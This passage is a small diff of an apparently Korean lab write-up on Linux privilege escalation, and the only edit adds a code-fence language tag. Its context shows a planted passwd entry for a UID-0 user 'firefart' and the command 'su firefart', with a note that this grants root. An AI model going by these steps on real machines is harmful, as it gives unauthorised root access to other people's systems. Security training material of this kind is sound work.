@@ -205,7 +205,7 @@ Please enter the new password: Complete line:
 firefart:figsoZwws4Zu6:0:0:pwned:/root:/bin/bash
 ```
 
-```
+```bash
 su firefart
 ```
 - firefart 계정으로 로그인하여 루트 권한을 획득할 수 있습니다.
